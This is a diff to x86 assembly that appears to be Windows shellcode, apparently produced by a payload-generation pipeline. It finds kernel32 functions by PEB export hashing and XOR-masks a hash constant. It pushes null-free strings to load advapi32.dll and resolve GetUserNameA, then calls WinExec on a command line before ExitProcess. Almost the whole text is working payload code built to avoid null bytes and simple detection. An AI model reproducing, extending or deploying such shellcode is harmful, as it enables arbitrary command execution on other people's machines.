@@ -149,20 +149,26 @@ main:
 
 ; -- kernel32.dll (peb) --------------------------------------------
 
-    ; LoadLibraryA  [ebp-0x28]
-    mov  eax, 0xec0e4e8e
+    ; GetProcAddress  [ebp-0x28]
+    mov  eax, 0x7d0cfdab
+    xor  eax, 0x01010101
     call resolve_export_by_hash
     mov  [ebp-0x28], eax
 
-    ; WinExec  [ebp-0x30]
+    ; LoadLibraryA  [ebp-0x2c]
+    mov  eax, 0xec0e4e8e
+    call resolve_export_by_hash
+    mov  [ebp-0x2c], eax
+
+    ; WinExec  [ebp-0x34]
     mov  eax, 0x0e8afe98
     call resolve_export_by_hash
-    mov  [ebp-0x30], eax
+    mov  [ebp-0x34], eax
 
-    ; ExitProcess  [ebp-0x34]
+    ; ExitProcess  [ebp-0x38]
     mov  eax, 0x73e2d87e
     call resolve_export_by_hash
-    mov  [ebp-0x34], eax
+    mov  [ebp-0x38], eax
 
 ; -- Loading advapi32.dll via LoadLibraryA --
 
@@ -176,23 +182,30 @@ main:
     push 0x61766461
     mov  esi, esp        ; ESI = "advapi32.dll"
     push esi                    ; lpLibFileName = &advapi32.dll
-    call dword ptr [ebp-0x28]
+    call dword ptr [ebp-0x2c]
     mov  [ebp-0x24], eax
     ; advapi32.dll base
     add  esp, 0x10
     ; pop string from stack
 
-    mov  ebx, [ebp-0x24]
-    call get_export_directory
-    call get_export_tables
-    call save_export_context
+; -- advapi32.dll (GetProcAddress) ---------------------------------
 
-; -- advapi32.dll (LoadLibraryA) -----------------------------------
+    ; GetUserNameA  [ebp-0x30]
+; emit_push: "GetUserNameA" (null-safe)
+; ESP = pointer to "GetUserNameA\0" after pushes
 
-    ; GetUserNameA  [ebp-0x2c]
-    mov  eax, 0x5c52aa34
-    call resolve_export_by_hash
-    mov  [ebp-0x2c], eax
+    xor  eax, eax
+    push eax
+    push 0x41656d61
+    push 0x4e726573
+    push 0x55746547
+    mov  esi, esp        ; ESI = "GetUserNameA"
+    push esi                    ; lpProcName
+    mov  eax, [ebp-0x24]
+    push eax                    ; hModule = advapi32.dll
+    call dword ptr [ebp-0x28]
+    mov  [ebp-0x30], eax
+    add  esp, 0x10
 
 ; -- String Construction --
 
@@ -238,7 +251,7 @@ wf_success:
     ; ExitProcess(uExitCode)
     xor  eax, eax
     push eax                      ; uExitCode
-    call dword ptr [ebp-0x34]
+    call dword ptr [ebp-0x38]
 wf_hang_0:
     jmp  wf_hang_0
 
@@ -248,7 +261,7 @@ wf_fail:
     mov  eax, 0x01010103
     xor  eax, 0x01010102
     push eax                      ; uExitCode
-    call dword ptr [ebp-0x34]
+    call dword ptr [ebp-0x38]
 wf_hang_1:
     jmp  wf_hang_1
 
@@ -256,22 +269,22 @@ wf_entry:
 
     ; LoadLibraryA(advapi32.dll) elided: already loaded by pipeline
     mov  eax, [ebp-0x24]
-    mov  [ebp-0x3c], eax
+    mov  [ebp-0x40], eax
     ; -> advapi_base
     mov  eax, 0x01010181
     xor  eax, 0x01010101
-    mov  [ebp-0x38], eax
+    mov  [ebp-0x3c], eax
     ; -> username_len
 
     ; GetUserNameA
-    lea  eax, [ebp-0x38]
+    lea  eax, [ebp-0x3c]
     push eax                      ; arg1
     lea  eax, [ebp-0x180]
     push eax                      ; arg0
-    call dword ptr [ebp-0x2c]
-    mov  [ebp-0x40], eax
+    call dword ptr [ebp-0x30]
+    mov  [ebp-0x44], eax
     ; -> getuser_ret
-    mov  eax, [ebp-0x40]
+    mov  eax, [ebp-0x44]
     test eax, eax
     jnz  wf_run_command
     jmp  wf_fail
@@ -283,10 +296,10 @@ wf_run_command:
     push eax                      ; uCmdShow
     lea  eax, [ebp-0x198]
     push eax                      ; lpCmdLine
-    call dword ptr [ebp-0x30]
-    mov  [ebp-0x44], eax
+    call dword ptr [ebp-0x34]
+    mov  [ebp-0x48], eax
     ; -> exec_ret
-    mov  eax, [ebp-0x44]
+    mov  eax, [ebp-0x48]
     test eax, eax
     jnz  wf_success
     jmp  wf_fail
